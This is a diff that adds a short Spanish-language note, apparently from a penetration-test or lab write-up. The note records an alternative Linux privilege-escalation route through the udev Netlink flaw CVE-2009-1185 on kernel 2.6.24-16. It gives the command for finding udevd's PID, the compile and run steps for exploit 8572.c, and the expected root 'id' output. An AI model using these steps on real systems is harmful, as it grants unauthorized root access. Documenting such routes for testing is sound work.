@@ -1,0 +1,9 @@
+# Via de escalada ALTERNATIVA verificada: udev Netlink (CVE-2009-1185)
+# Aplicable al kernel 2.6.24-16 del objetivo. Se documenta como segunda via
+# reproducible; la via principal entregada es NFS no_root_squash (escal_05).
+cat /proc/net/netlink | awk '{print $2}'   # PID del proceso udevd
+# exploit 8572.c compilado como i686, ejecutado pasando el PID de udevd:
+#   gcc -m32 -o udev 8572.c ; ./udev <PID_udevd>
+# Resultado esperado tras el disparo:
+id
+uid=0(root) gid=0(root)
